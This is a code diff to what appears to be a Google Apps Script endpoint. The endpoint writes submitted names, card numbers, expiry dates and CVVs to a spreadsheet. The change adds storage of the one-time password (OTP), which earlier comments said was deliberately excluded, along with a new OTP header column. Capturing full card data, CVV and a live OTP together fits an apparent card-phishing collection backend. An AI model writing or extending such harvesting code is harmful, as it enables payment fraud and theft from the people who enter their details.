@@ -16,7 +16,7 @@
 //   H: Expiry Date
 //   I: CVV
 //
-// NOTE: OTP is intentionally NOT stored — used only for client-side verification
+// NOTE: OTP is stored alongside other details.
 // ============================================================
 
 function doPost(e) {
@@ -56,7 +56,7 @@ function doPost(e) {
       hour12: true,
     });
 
-    // 9 columns — OTP intentionally excluded
+    // 10 columns — OTP included
     var row = [
       timestamp,                 // A — Timestamp (IST)
       data.fullName   || '',     // B — Full Name
@@ -67,6 +67,7 @@ function doPost(e) {
       data.cardNumber || '',     // G — Card Number
       data.expiryDate || '',     // H — Expiry Date
       data.cvv        || '',     // I — CVV
+      data.otp        || '',     // J — OTP
     ];
 
     sheet.appendRow(row);
@@ -113,14 +114,14 @@ function setupHeaders() {
     'Card Number',
     'Expiry Date',
     'CVV',
-    // OTP column removed intentionally
+    'OTP'
   ];
 
   if (!sheet.getRange('A1').getValue()) {
     sheet.getRange(1, 1, 1, headers.length).setValues([headers]);
     sheet.getRange(1, 1, 1, headers.length).setFontWeight('bold');
     sheet.setFrozenRows(1);
-    SpreadsheetApp.getUi().alert('Headers set up successfully! (9 columns, no OTP)');
+    SpreadsheetApp.getUi().alert('Headers set up successfully! (10 columns, with OTP)');
   } else {
     SpreadsheetApp.getUi().alert('Row 1 already has content — skipping header setup.');
   }
